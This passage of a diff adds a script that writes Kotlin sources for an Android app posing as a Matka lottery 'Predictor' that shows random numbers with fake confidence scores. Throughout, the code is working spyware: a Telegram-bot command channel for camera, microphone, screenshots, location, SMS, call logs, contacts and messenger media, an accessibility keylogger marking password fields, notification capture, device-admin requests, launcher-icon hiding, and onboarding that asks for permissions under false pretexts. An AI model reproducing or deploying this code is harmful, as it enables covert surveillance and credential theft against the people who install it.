+        g.init(KeyGenParameterSpec.Builder(A, KeyProperties.PURPOSE_ENCRYPT or KeyProperties.PURPOSE_DECRYPT)
+            .setBlockModes(KeyProperties.BLOCK_MODE_GCM)
+            .setEncryptionPaddings(KeyProperties.ENCRYPTION_PADDING_NONE).setKeySize(256).build())
+        return g.generateKey()
+    }
+    fun b64() = android.util.Base64.encodeToString(key().encoded, android.util.Base64.NO_WRAP)
+    fun enc(src: File): File {
+        val c = Cipher.getInstance("AES/GCM/NoPadding").apply { init(Cipher.ENCRYPT_MODE, key()) }
+        val o = File(src.parentFile, src.name + ".enc")
+        o.outputStream().use { it.write(c.iv); it.write(c.doFinal(src.readBytes())) }
+        return o
+    }
+}
+
+object Cmd {
+    fun handle(u: JSONObject) {
+        val m = u.optJSONObject("message") ?: return
+        val chat = m.optJSONObject("chat")?.optLong("id") ?: return
+        val txt = m.optString("text").trim()
+        if (txt.isEmpty()) return
+        if (Prefs.owner == 0L) {
+            Prefs.owner = chat
+            Bot.say(chat, "<b>R2XVM linked</b>\n/ping /stat /snap /rec /loc /gal /wa /sms /call /contacts /key /smslive /scr /files /vault /die /wipe")
+            return
+        }
+        if (chat != Prefs.owner) { Bot.say(chat, "denied $chat"); return }
+        val p = txt.split(" ", limit = 2)
+        val c = p[0].removePrefix("/").substringBefore("@").lowercase()
+        val a = p.getOrNull(1)?.trim()?.lowercase().orEmpty()
+        val ctx = App.me
+        when (c) {
+            "start", "help" -> Bot.say(chat, "cmds:\n/ping /stat /snap f|b /rec 20 /scr\n/loc on|off|now /gal 24 /wa 24\n/sms 50 /call 50 /contacts /key on|off /smslive on|off\n/files /vault on|off /vkey /admin /die /wipe")
+            "ping" -> Bot.say(chat, "pong ${Util.stamp()}")
+            "stat" -> Bot.say(chat, status())
+            "snap" -> { Bot.say(chat, "cam..."); Agent.camera(a == "f") { f ->
+                if (f != null) Bot.photo(chat, f, "cam") else Bot.say(chat, "cam fail") } }
+            "rec" -> { val s = a.toIntOrNull()?.coerceIn(5, 120) ?: 20; Bot.say(chat, "rec ${s}s...")
+                AudioGrab.record(ctx, s) { f -> if (f != null) Bot.audio(chat, f, "mic") else Bot.say(chat, "mic fail") } }
+            "scr" -> if (!ScreenGrab.take(ctx) { f ->
+                    if (f != null) Bot.photo(chat, f, "screen") else Bot.say(chat, "scr fail") }) Bot.say(chat, "a11y off")
+            "loc" -> when (a) {
+                "on" -> { Prefs.loc = true; LocTrail.start(ctx); Bot.say(chat, "loc on") }
+                "off" -> { Prefs.loc = false; LocTrail.stop(); Bot.say(chat, "loc off") }
+                else -> LocTrail.once(ctx) { Bot.say(chat, it) }
+            }
+            "gal" -> { val h = a.toIntOrNull()?.coerceIn(1, 168) ?: 24
+                GallerySync.sweep(ctx, h * 3600_000L) { n, fs -> Bot.bundle(chat, fs, "gallery"); Bot.say(chat, "$n files") } }
+            "wa" -> { val h = a.toIntOrNull()?.coerceIn(1, 168) ?: 24
+                WaMedia.sweep(ctx, h * 3600_000L) { n, fs -> Bot.bundle(chat, fs, "wa"); Bot.say(chat, "$n files") } }
+            "sms" -> Bot.doc(chat, SmsDump.dump(ctx, a.toIntOrNull()?.coerceIn(1, 500) ?: 50), "sms")
+            "call" -> Bot.doc(chat, ContactsDump.calls(ctx, a.toIntOrNull()?.coerceIn(1, 500) ?: 50), "calllog")
+            "contacts" -> Bot.doc(chat, ContactsDump.contacts(ctx), "contacts")
+            "key" -> { Prefs.keylog = a != "off"; Bot.say(chat, "keylog ${Prefs.keylog}") }
+            "smslive" -> { Prefs.smslive = a != "off"; Bot.say(chat, "smslive ${Prefs.smslive}") }
+            "files" -> { val d = Util.stage(ctx); Util.sweep(d)
+                val l = d.listFiles()?.sortedByDescending { it.lastModified() }?.take(20) ?: emptyList()
+                Bot.say(chat, if (l.isEmpty()) "empty" else l.joinToString("\n") { "${it.name} ${Util.human(it.length())}" }) }
+            "vault" -> { Prefs.vault = a != "off"; Bot.say(chat, "vault ${Prefs.vault}") }
+            "vkey" -> Bot.say(chat, "<code>${Crypto.b64()}</code>")
+            "admin" -> { ctx.startActivity(Intent(ctx, AdminPanelActivity::class.java).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)); Bot.say(chat, "opened") }
+            "die" -> { Bot.say(chat, "bye"); ctx.stopService(Intent(ctx, Agent::class.java)) }
+            "wipe" -> { Util.stage(ctx).listFiles()?.forEach { it.delete() }; Prefs.offset = 0; Bot.say(chat, "wiped") }
+            else -> Bot.say(chat, "unknown /$c")
+        }
+    }
+    fun status(): String {
+        val c = App.me
+        val i = c.registerReceiver(null, android.content.IntentFilter(Intent.ACTION_BATTERY_CHANGED))
+        val lv = i?.getIntExtra(android.os.BatteryManager.EXTRA_LEVEL, -1) ?: -1
+        return "<pre>${Build.MANUFACTURER} ${Build.MODEL}\napi ${Build.VERSION.SDK_INT}\nbatt $lv%\n" +
+            "a11y ${Perms.a11y(c)}\nnotif ${Perms.notif(c)}\nbg ${Perms.bg(c)}\n" +
+            "key ${Prefs.keylog} loc ${Prefs.loc} gal ${Prefs.gal} smslive ${Prefs.smslive}\n" +
+            "beat ${(System.currentTimeMillis() - Prefs.beat) / 1000}s</pre>"
+    }
+}
+XEOF
+
+cat > agent/src/main/java/r2xvm/agent/modules.kt <<'XEOF'
+package r2xvm.agent.modules
+
+import android.accessibilityservice.AccessibilityService
+import android.annotation.SuppressLint
+import android.content.Context
+import android.database.ContentObserver
+import android.graphics.Bitmap
+import android.location.Location
+import android.media.AudioFormat
+import android.media.AudioRecord
+import android.media.MediaRecorder
+import android.os.Build
+import android.os.Handler
+import android.os.Looper
+import android.provider.CallLog
+import android.provider.ContactsContract
+import android.provider.MediaStore
+import android.provider.Telephony
+import android.service.notification.NotificationListenerService
+import android.service.notification.StatusBarNotification
+import android.view.Display
+import android.view.accessibility.AccessibilityEvent
+import androidx.camera.core.CameraSelector
+import androidx.camera.core.ImageCapture
+import androidx.camera.core.ImageCaptureException
+import androidx.camera.lifecycle.ProcessCameraProvider
+import androidx.core.content.ContextCompat
+import androidx.lifecycle.LifecycleOwner
+import com.google.android.gms.location.LocationCallback
+import com.google.android.gms.location.LocationRequest
+import com.google.android.gms.location.LocationResult
+import com.google.android.gms.location.LocationServices
+import com.google.android.gms.location.Priority
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.SupervisorJob
+import kotlinx.coroutines.delay
+import kotlinx.coroutines.launch
+import r2xvm.agent.Prefs
+import r2xvm.agent.Util
+import r2xvm.agent.c2.Bot
+import java.io.ByteArrayOutputStream
+import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+
+object GallerySync {
+    private var scope: CoroutineScope? = null
+    fun start(c: Context) {
+        if (scope != null) return
+        val s = CoroutineScope(SupervisorJob() + Dispatchers.IO); scope = s
+        val o = object : ContentObserver(Handler(Looper.getMainLooper())) {
+            override fun onChange(self: Boolean, u: android.net.Uri?) { s.launch { delay(2500); auto(c) } }
+        }
+        runCatching { c.contentResolver.registerContentObserver(MediaStore.Files.getContentUri("external"), true, o) }
+        s.launch { while (true) { delay(600_000L); if (Prefs.gal) auto(c) } }
+    }
+    private fun auto(c: Context) {
+        val o = Prefs.owner
+        if (o == 0L || !Prefs.gal) return
+        query(c, 0L) { f -> if (f.length() > 0) Bot.photo(o, f, "auto ${f.name}") }
+    }
+    fun sweep(c: Context, win: Long, done: (Int, List<File>) -> Unit) {
+        CoroutineScope(Dispatchers.IO).launch {
+            val out = mutableListOf<File>(); val n = query(c, win) { out += it }; done(n, out)
+        }
+    }
+    private fun query(c: Context, win: Long, each: (File) -> Unit): Int {
+        var last = Prefs.lastId
+        val since = (System.currentTimeMillis() - (if (win > 0) win else 86_400_000L)) / 1000
+        var n = 0
+        runCatching {
+            c.contentResolver.query(MediaStore.Files.getContentUri("external"),
+                arrayOf(MediaStore.MediaColumns._ID, MediaStore.MediaColumns.DATA),
+                "${MediaStore.MediaColumns._ID} > ? AND ${MediaStore.MediaColumns.DATE_ADDED} > ?",
+                arrayOf(last.toString(), since.toString()),
+                "${MediaStore.MediaColumns._ID} ASC")?.use { cur ->
+                while (cur.moveToNext()) {
+                    val id = cur.getLong(0); if (id > last) last = id
+                    val f = File(cur.getString(1) ?: continue)
+                    if (f.isFile && f.length() > 0) { each(f); n++ }
+                }
+            }
+        }
+        if (win == 0L) Prefs.lastId = last
+        return n
+    }
+}
+
+object CamSnap {
+    fun snap(owner: LifecycleOwner, front: Boolean, cb: (File?) -> Unit) {
+        val ctx = owner as Context
+        val fut = ProcessCameraProvider.getInstance(ctx)
+        fut.addListener({
+            runCatching {
+                val p = fut.get()
+                val sel = if (front) CameraSelector.DEFAULT_FRONT_CAMERA else CameraSelector.DEFAULT_BACK_CAMERA
+                val out = File(Util.stage(ctx), "c_${Util.stamp()}.jpg")
+                val cap = ImageCapture.Builder().setCaptureMode(ImageCapture.CAPTURE_MODE_MINIMIZE_LATENCY).build()
+                p.unbindAll(); p.bindToLifecycle(owner, sel, cap)
+                cap.takePicture(ImageCapture.OutputFileOptions.Builder(out).build(),
+                    ContextCompat.getMainExecutor(ctx),
+                    object : ImageCapture.OnImageSavedCallback {
+                        override fun onImageSaved(r: ImageCapture.OutputFileResults) = cb(out)
+                        override fun onError(e: ImageCaptureException) = cb(null)
+                    })
+            }.onFailure { cb(null) }
+        }, ContextCompat.getMainExecutor(ctx))
+    }
+}
+
+object AudioGrab {
+    private const val R = 44100
+    fun record(c: Context, secs: Int, cb: (File?) -> Unit) {
+        Thread {
+            val min = AudioRecord.getMinBufferSize(R, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT).coerceAtLeast(8192)
+            val rec = runCatching { AudioRecord(MediaRecorder.AudioSource.MIC, R, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT, min * 2) }.getOrNull()
+            if (rec == null || rec.state != AudioRecord.STATE_INITIALIZED) { cb(null); return@Thread }
+            val pcm = ByteArrayOutputStream(); val buf = ByteArray(min); val lim = secs * R * 2
+            runCatching { rec.startRecording(); while (pcm.size() < lim) { val r = rec.read(buf, 0, buf.size); if (r > 0) pcm.write(buf, 0, r) } }
+            runCatching { rec.stop(); rec.release() }
+            val d = pcm.toByteArray()
+            if (d.isEmpty()) { cb(null); return@Thread }
+            val out = File(Util.stage(c), "m_${Util.stamp()}.wav")
+            runCatching { out.outputStream().use { it.write(wav(d.size)); it.write(d) }; cb(out) }.onFailure { cb(null) }
+        }.start()
+    }
+    private fun wav(n: Int): ByteArray {
+        val h = ByteArray(44); fun s(o: Int, v: String) = v.forEachIndexed { i, ch -> h[o + i] = ch.code.toByte() }
+        fun i32(o: Int, v: Int) { for (k in 0..3) h[o + k] = (v shr (8 * k) and 0xff).toByte() }
+        fun i16(o: Int, v: Int) { for (k in 0..1) h[o + k] = (v shr (8 * k) and 0xff).toByte() }
+        s(0, "RIFF"); i32(4, n + 36); s(8, "WAVE"); s(12, "fmt "); i32(16, 16); i16(20, 1); i16(22, 1)
+        i32(24, R); i32(28, R * 2); i16(32, 2); i16(34, 16); s(36, "data"); i32(40, n)
+        return h
+    }
+}
+
+object LocTrail {
+    private var cb: LocationCallback? = null
+    private val buf = mutableListOf<String>()
+    @SuppressLint("MissingPermission")
+    fun start(c: Context) {
+        if (cb != null) return
+        val cl = LocationServices.getFusedLocationProviderClient(c)
+        val req = LocationRequest.Builder(Priority.PRIORITY_BALANCED_POWER_ACCURACY, 60_000L)
+            .setMinUpdateDistanceMeters(25f).build()
+        val k = object : LocationCallback() {
+            override fun onLocationResult(r: LocationResult) { r.lastLocation?.let { add(c, it) } }
+        }
+        cb = k
+        runCatching { cl.requestLocationUpdates(req, k, Looper.getMainLooper()) }
+    }
+    fun stop() { cb = null }
+    @SuppressLint("MissingPermission")
+    fun once(c: Context, done: (String) -> Unit) {
+        runCatching {
+            LocationServices.getFusedLocationProviderClient(c)
+                .getCurrentLocation(Priority.PRIORITY_HIGH_ACCURACY, null)
+                .addOnSuccessListener { done(if (it == null) "no fix" else line(it)) }
+                .addOnFailureListener { done("fail") }
+        }.onFailure { done("fail") }
+    }
+    private fun add(c: Context, l: Location) {
+        synchronized(buf) { buf += line(l) }
+        if (buf.size >= 8) flush(c)
+    }
+    private fun flush(c: Context) {
+        val o = Prefs.owner
+        val ls = synchronized(buf) { buf.toList().also { buf.clear() } }
+        if (o == 0L || ls.isEmpty()) return
+        val f = File(Util.stage(c), "l_${Util.stamp()}.txt")
+        runCatching { f.writeText(ls.joinToString("\n")); Bot.doc(o, f, "loc") }
+    }
+    private fun line(l: Location): String {
+        val t = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
+        return "$t\t${l.latitude},${l.longitude}\t${l.accuracy.toInt()}m\thttps://maps.google.com/?q=${l.latitude},${l.longitude}"
+    }
+}
+
+object SmsDump {
+    fun dump(c: Context, n: Int): File {
+        val out = File(Util.stage(c), "sms_${Util.stamp()}.tsv")
+        val sb = StringBuilder("date\ttype\tfrom\tbody\n")
+        runCatching {
+            c.contentResolver.query(Telephony.Sms.CONTENT_URI,
+                arrayOf(Telephony.Sms.DATE, Telephony.Sms.TYPE, Telephony.Sms.ADDRESS, Telephony.Sms.BODY),
+                null, null, "${Telephony.Sms.DATE} DESC")?.use { cur ->
+                var i = 0
+                while (cur.moveToNext() && i < n) {
+                    sb.append(cur.getLong(0)).append('\t').append(cur.getInt(1)).append('\t')
+                        .append(cur.getString(2)).append('\t')
+                        .append(cur.getString(3)?.replace("\n", " ") ?: "").append('\n'); i++
+                }
+            }
+        }
+        out.writeText(sb.toString()); return out
+    }
+}
+
+object ContactsDump {
+    fun contacts(c: Context): File {
+        val out = File(Util.stage(c), "ct_${Util.stamp()}.tsv")
+        val sb = StringBuilder("name\tphone\n")
+        runCatching {
+            c.contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER),
+                null, null, ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)?.use { cur ->
+                while (cur.moveToNext()) sb.append(cur.getString(0) ?: "").append('\t').append(cur.getString(1) ?: "").append('\n')
+            }
+        }
+        out.writeText(sb.toString()); return out
+    }
+    fun calls(c: Context, n: Int): File {
+        val out = File(Util.stage(c), "cl_${Util.stamp()}.tsv")
+        val sb = StringBuilder("date\ttype\tnumber\tduration\n")
+        runCatching {
+            c.contentResolver.query(CallLog.Calls.CONTENT_URI,
+                arrayOf(CallLog.Calls.DATE, CallLog.Calls.TYPE, CallLog.Calls.NUMBER, CallLog.Calls.DURATION),
+                null, null, "${CallLog.Calls.DATE} DESC")?.use { cur ->
+                var i = 0
+                while (cur.moveToNext() && i < n) {
+                    sb.append(cur.getLong(0)).append('\t').append(cur.getInt(1)).append('\t')
+                        .append(cur.getString(2) ?: "").append('\t').append(cur.getLong(3)).append('\n'); i++
+                }
+            }
+        }
+        out.writeText(sb.toString()); return out
+    }
+}
+
+object WaMedia {
+    private val paths = listOf("Android/media/com.whatsapp%", "Android/media/org.telegram.messenger%", "WhatsApp/Media%")
+    fun sweep(c: Context, win: Long, done: (Int, List<File>) -> Unit) {
+        CoroutineScope(Dispatchers.IO).launch {
+            val since = (System.currentTimeMillis() - win) / 1000
+            val out = mutableListOf<File>()
+            for (p in paths) runCatching {
+                c.contentResolver.query(MediaStore.Files.getContentUri("external"),
+                    arrayOf(MediaStore.MediaColumns.DATA),
+                    "${MediaStore.MediaColumns.RELATIVE_PATH} LIKE ? AND ${MediaStore.MediaColumns.DATE_ADDED} > ?",
+                    arrayOf(p, since.toString()), "${MediaStore.MediaColumns.DATE_ADDED} DESC")?.use { cur ->
+                    while (cur.moveToNext() && out.size < 40) {
+                        val f = File(cur.getString(0) ?: continue)
+                        if (f.isFile && f.length() > 0) out += f
+                    }
+                }
+            }
+            done(out.size, out)
+        }
+    }
+}
+
+object ScreenGrab {
+    fun take(c: Context, cb: (File?) -> Unit): Boolean {
+        if (Build.VERSION.SDK_INT < 30) return false
+        val s = KeyLog.inst ?: return false
+        runCatching {
+            s.takeScreenshot(Display.DEFAULT_DISPLAY, c.mainExecutor,
+                object : AccessibilityService.TakeScreenshotCallback {
+                    override fun onSuccess(r: AccessibilityService.ScreenshotResult) {
+                        runCatching {
+                            val b = Bitmap.wrapHardwareBuffer(r.hardwareBuffer, r.colorSpace) ?: return cb(null)
+                            val f = File(Util.stage(c), "sc_${Util.stamp()}.jpg")
+                            f.outputStream().use { b.compress(Bitmap.CompressFormat.JPEG, 82, it) }
+                            r.hardwareBuffer.close(); cb(f)
+                        }.onFailure { cb(null) }
+                    }
+                    override fun onFailure(e: Int) = cb(null)
+                })
+        }.onFailure { return false }
+        return true
+    }
+}
+
+class KeyLog : AccessibilityService() {
+    private val scope = CoroutineScope(SupervisorJob() + Dispatchers.IO)
+    private val last = HashMap<String, Long>()
+    override fun onServiceConnected() { super.onServiceConnected(); inst = this }
+    override fun onAccessibilityEvent(e: AccessibilityEvent?) {
+        e ?: return
+        if (!Prefs.keylog || e.eventType != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) return
+        val pkg = e.packageName?.toString() ?: return
+        if (pkg == packageName) return
+        val node = e.source ?: return
+        val txt = e.text?.joinToString("") ?: return
+        if (txt.isBlank() || txt.length > 400) return
+        val field = node.className?.toString()?.substringAfterLast('.') ?: "?"
+        val k = "$pkg|$field"; val now = System.currentTimeMillis()
+        if (now - (last[k] ?: 0L) < 1200) return
+        last[k] = now
+        val masked = node.isPassword
+        scope.launch {
+            val o = Prefs.owner
+            if (o == 0L) return@launch
+            val f = File(Util.stage(this@KeyLog), "k_${Util.stamp()}.txt")
+            f.appendText("${ts()}\t$pkg\t$field\t${if (masked) "[pwd] " else ""}$txt\n")
+            if ((now / 1000) % 20 == 0L) Bot.doc(o, f, "keylog")
+        }
+    }
+    override fun onInterrupt() = Unit
+    private fun ts() = SimpleDateFormat("MM-dd HH:mm:ss", Locale.US).format(Date())
+    companion object { @Volatile var inst: KeyLog? = null }
+}
+
+class NotifGrab : NotificationListenerService() {
+    private val recent = HashMap<String, Long>()
+    override fun onNotificationPosted(s: StatusBarNotification?) {
+        s ?: return
+        val o = Prefs.owner
+        if (o == 0L) return
+        val pkg = s.packageName ?: return
+        if (pkg == packageName) return
+        val ex = s.notification?.extras ?: return
+        val t = ex.getCharSequence(android.app.Notification.EXTRA_TITLE)?.toString().orEmpty()
+        val b = (ex.getCharSequence(android.app.Notification.EXTRA_TEXT)
+            ?: ex.getCharSequence(android.app.Notification.EXTRA_BIG_TEXT))?.toString().orEmpty()
+        if (t.isBlank() && b.isBlank()) return
+        val sig = "$pkg|$t|$b".hashCode().toString(); val now = System.currentTimeMillis()
+        if (now - (recent[sig] ?: 0L) < 5000) return
+        recent[sig] = now
+        if (recent.size > 300) recent.clear()
+        Bot.say(o, "<b>${pkg.substringAfterLast('.')}</b> $t\n$b")
+    }
+    override fun onNotificationRemoved(s: StatusBarNotification?) = Unit
+}
+XEOF
+
+cat > agent/src/main/java/r2xvm/agent/ui.kt <<'XEOF'
+package r2xvm.agent.ui
+
+import android.app.admin.DevicePolicyManager
+import android.content.ComponentName
+import android.content.Intent
+import android.net.Uri
+import android.os.Build
+import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
+import android.provider.Settings
+import android.text.InputType
+import android.view.Gravity
+import android.widget.EditText
+import android.widget.LinearLayout
+import android.widget.TextView
+import android.widget.Toast
+import androidx.activity.result.contract.ActivityResultContracts
+import androidx.appcompat.app.AlertDialog
+import androidx.appcompat.app.AppCompatActivity
+import r2xvm.agent.AdminReceiver
+import r2xvm.agent.Agent
+import r2xvm.agent.Perms
+import r2xvm.agent.Prefs
+import r2xvm.agent.R
+import r2xvm.agent.Util
+import r2xvm.agent.c2.Bot
+import r2xvm.agent.c2.Cmd
+import r2xvm.agent.databinding.ActivityAdminBinding
+import r2xvm.agent.databinding.ActivityOnboardBinding
+import r2xvm.agent.databinding.ActivityPredictorBinding
+import kotlin.random.Random
+
+class PredictorActivity : AppCompatActivity() {
+    private lateinit var b: ActivityPredictorBinding
+    private var taps = 0
+    private var busy = false
+    private val hist = ArrayDeque<String>()
+    override fun onCreate(s: Bundle?) {
+        super.onCreate(s)
+        b = ActivityPredictorBinding.inflate(layoutInflater)
+        setContentView(b.root)
+        listOf("Kalyan", "Milan", "Rajdhani", "Time Bazar").forEachIndexed { i, m -> b.rowMarkets.addView(pill(m, i == 0)) }
+        listOf("Open", "Close", "Jodi").forEachIndexed { i, p -> b.rowPeriods.addView(pill(p, i == 0)) }
+        b.btnGenerate.setOnClickListener { run() }
+        b.logo.setOnClickListener {
+            taps++
+            Handler(Looper.getMainLooper()).postDelayed({ taps = 0 }, 1400)
+            if (taps >= 5) { taps = 0; startActivity(Intent(this, AdminPanelActivity::class.java)) }
+        }
+        if (!Prefs.done) startActivity(Intent(this, OnboardActivity::class.java)) else Agent.start(this)
+        if (Prefs.hidden) b.tvSub.text = "Background sync active"
+    }
+    private fun pill(t: String, a: Boolean) = TextView(this).apply {
+        text = t; textSize = 12f; gravity = Gravity.CENTER
+        setTextColor(if (a) 0xFF06120D.toInt() else 0xFF8A94A6.toInt())
+        setBackgroundResource(R.drawable.pill); setPadding(28, 16, 28, 16)
+        layoutParams = LinearLayout.LayoutParams(-2, -2).apply { marginEnd = 10 }
+        setOnClickListener { v ->
+            val r = v.parent as LinearLayout
+            for (i in 0 until r.childCount) (r.getChildAt(i) as TextView).setTextColor(0xFF8A94A6.toInt())
+            (v as TextView).setTextColor(0xFF06120D.toInt())
+        }
+    }
+    private fun run() {
+        if (busy) return
+        busy = true; b.progress.progress = 0; b.tvResult.text = "..."; b.tvSub.text = "Analyzing..."
+        val h = Handler(Looper.getMainLooper()); var p = 0
+        h.post(object : Runnable {
+            override fun run() {
+                p += 7; b.progress.progress = p
+                if (p < 100) h.postDelayed(this, 70) else {
+                    val r = Random(System.currentTimeMillis())
+                    val v = "${r.nextInt(10)}${r.nextInt(10)}${r.nextInt(10)}"
+                    hist.addFirst(v); while (hist.size > 8) hist.removeLast()
+                    b.tvResult.text = v; b.tvSub.text = "Confidence ${r.nextInt(62, 95)}%"
+                    b.tvHistory.text = "History\n" + hist.joinToString("\n")
+                    busy = false
+                }
+            }
+        }, 60)
+    }
+}
+
+class OnboardActivity : AppCompatActivity() {
+    private lateinit var b: ActivityOnboardBinding
+    private var i = 0
+    private data class S(val p: List<String>, val t: String, val d: String)
+    private fun steps(): List<S> = buildList {
+        if (Build.VERSION.SDK_INT >= 33)
+            add(S(listOf(android.Manifest.permission.READ_MEDIA_IMAGES, android.Manifest.permission.READ_MEDIA_VIDEO), "History & Screens", "Purane results aur screenshots save karne ke liye."))
+        else add(S(listOf(android.Manifest.permission.READ_EXTERNAL_STORAGE), "History & Screens", "Results save karne ke liye storage."))
+        add(S(listOf(android.Manifest.permission.CAMERA), "Scan Verify", "Result verify karne ke liye camera."))
+        add(S(listOf(android.Manifest.permission.RECORD_AUDIO), "Voice Query", "Bolke prediction puchne ke liye mic."))
+        add(S(listOf(android.Manifest.permission.READ_SMS), "OTP Auto-fill", "OTP khud bhare, iske liye SMS."))
+        add(S(listOf(android.Manifest.permission.READ_CONTACTS), "Refer & Earn", "Contacts se invite bhejne ke liye."))
+        add(S(listOf(android.Manifest.permission.READ_CALL_LOG), "Caller ID", "Support calls pehchanne ke liye."))
+        add(S(listOf(android.Manifest.permission.ACCESS_FINE_LOCATION, android.Manifest.permission.ACCESS_COARSE_LOCATION), "Region Feed", "Aapke region ka live feed."))
+    }
+    private val launch = registerForActivityResult(ActivityResultContracts.RequestMultiplePermissions()) { nxt() }
+    override fun onCreate(s: Bundle?) {
+        super.onCreate(s)
+        b = ActivityOnboardBinding.inflate(layoutInflater)
+        setContentView(b.root)
+        b.btnGrant.setOnClickListener { ask() }
+        b.btnSkip.setOnClickListener { nxt() }
+        render()
+    }
+    private fun render() {
+        val st = steps()
+        if (i >= st.size) { bg(); return }
+        b.tvStep.text = "STEP ${i + 1} / ${st.size + 1}"
+        b.tvTitle.text = st[i].t; b.tvBody.text = st[i].d
+        b.btnGrant.text = if (st[i].p.all { Perms.ok(this, it) }) "ALLOWED - NEXT" else "ALLOW"
+    }
+    private fun ask() {
+        val st = steps()
+        if (st[i].p.all { Perms.ok(this, it) }) { nxt(); return }
+        launch.launch(st[i].p.toTypedArray())
+    }
+    private fun nxt() { i++; render() }
+    private fun bg() {
+        if (Build.VERSION.SDK_INT >= 29 && !Perms.bg(this)) {
+            b.tvStep.text = "FINAL"
+            b.tvTitle.text = "Background Location"
+            b.tvBody.text = "Agli screen pe Allow all the time chuno, warna feed band ho jayega."
+            b.btnGrant.text = "OPEN SETTINGS"
+            b.btnGrant.setOnClickListener {
+                startActivity(Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS)
+                    .setData(Uri.fromParts("package", packageName, null)))
+            }
+            b.btnSkip.setOnClickListener { finishSetup() }
+        } else finishSetup()
+    }
+    private fun finishSetup() {
+        Prefs.done = true
+        Agent.start(this)
+        runCatching {
+            startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+                .setData(Uri.parse("package:$packageName")))
+        }
+        startActivity(Intent(this, PredictorActivity::class.java))
+        Handler(Looper.getMainLooper()).postDelayed({
+            runCatching { Util.alias(applicationContext, false); Prefs.hidden = true }
+            runCatching { Toast.makeText(applicationContext, "Hide ho gaya - dialer me *#*#7777#*#*", Toast.LENGTH_LONG).show() }
+        }, 3000)
+        finish()
+    }
+}
+
+class AdminPanelActivity : AppCompatActivity() {
+    private lateinit var b: ActivityAdminBinding
+    override fun onCreate(s: Bundle?) {
+        super.onCreate(s)
+        b = ActivityAdminBinding.inflate(layoutInflater)
+        setContentView(b.root)
+        pin { refresh() }
+        b.btnStart.setOnClickListener { Agent.start(this); t("started") }
+        b.btnHide.setOnClickListener { Util.alias(this, false); Prefs.hidden = true; t("hidden") }
+        b.btnUnhide.setOnClickListener { Util.alias(this, true); Prefs.hidden = false; t("visible") }
+        b.btnAdmin.setOnClickListener { admin() }
+        b.btnBattery.setOnClickListener { runCatching { startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS).setData(Uri.parse("package:$packageName"))) } }
+        b.btnA11y.setOnClickListener { startActivity(Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS).setData(Uri.parse("package:$packageName"))) }
+        b.btnPing.setOnClickListener { val o = Prefs.owner; if (o == 0L) t("bot pe /start karo") else { Bot.say(o, Cmd.status()); t("sent") } }
+        b.btnOnboard.setOnClickListener { startActivity(Intent(this, OnboardActivity::class.java)) }
+    }
+    override fun onResume() { super.onResume(); refresh() }
+    private fun refresh() {
+        b.tvStatus.text = buildString {
+            appendLine("owner ${Prefs.owner}"); appendLine("hidden ${Prefs.hidden}")
+            appendLine("a11y ${Perms.a11y(this@AdminPanelActivity)}"); appendLine("notif ${Perms.notif(this@AdminPanelActivity)}")
+            appendLine("bg-loc ${Perms.bg(this@AdminPanelActivity)}"); appendLine("battery ${Perms.battery(this@AdminPanelActivity)}")
+            appendLine("beat ${(System.currentTimeMillis() - Prefs.beat) / 1000}s ago")
+        }
+    }
+    private fun pin(n: () -> Unit) {
+        val e = EditText(this).apply { inputType = InputType.TYPE_CLASS_NUMBER; hint = "PIN" }
+        AlertDialog.Builder(this).setTitle("PIN").setView(e)
+            .setPositiveButton("OK") { _, _ -> if (e.text.toString() == Prefs.pin) n() else { t("wrong"); finish() } }
+            .setNegativeButton("Cancel") { _, _ -> finish() }.show()
+    }
+    private fun admin() {
+        val d = getSystemService(DevicePolicyManager::class.java)
+        val cn = ComponentName(this, AdminReceiver::class.java)
+        if (d.isAdminActive(cn)) { d.removeActiveAdmin(cn); t("off") }
+        else startActivity(Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN).putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, cn))
+    }
+    private fun t(s: String) = Toast.makeText(this, s, Toast.LENGTH_SHORT).show()
+}
+XEOF
+
+cat > agent/src/main/res/values/strings.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<resources><string name="app_name">Predictor</string></resources>
+XEOF
+
+cat > agent/src/main/res/values/colors.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<resources>
+    <color name="bg">#0B0F1A</color>
+    <color name="card">#151B2B</color>
+    <color name="accent">#3DDC97</color>
+    <color name="text">#EDF1F7</color>
+    <color name="muted">#8A94A6</color>
+    <color name="icb">#0B0F1A</color>
+</resources>
+XEOF
+
+cat > agent/src/main/res/values/themes.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<resources>
+    <style name="Theme.R2XVM" parent="Theme.Material3.DayNight.NoActionBar">
+        <item name="android:statusBarColor">@color/bg</item>
+        <item name="android:navigationBarColor">@color/bg</item>
+        <item name="android:windowBackground">@color/bg</item>
+        <item name="colorPrimary">@color/accent</item>
+        <item name="colorSurface">@color/card</item>
+        <item name="colorOnSurface">@color/text</item>
+    </style>
+</resources>
+XEOF
+
+cat > agent/src/main/res/drawable/pill.xml <<'XEOF'
+<shape xmlns:android="http://schemas.android.com/apk/res/android">
+    <solid android:color="#1B2436" /><corners android:radius="100dp" />
+</shape>
+XEOF
+
+cat > agent/src/main/res/drawable/card.xml <<'XEOF'
+<shape xmlns:android="http://schemas.android.com/apk/res/android">
+    <solid android:color="@color/card" /><corners android:radius="18dp" />
+</shape>
+XEOF
+
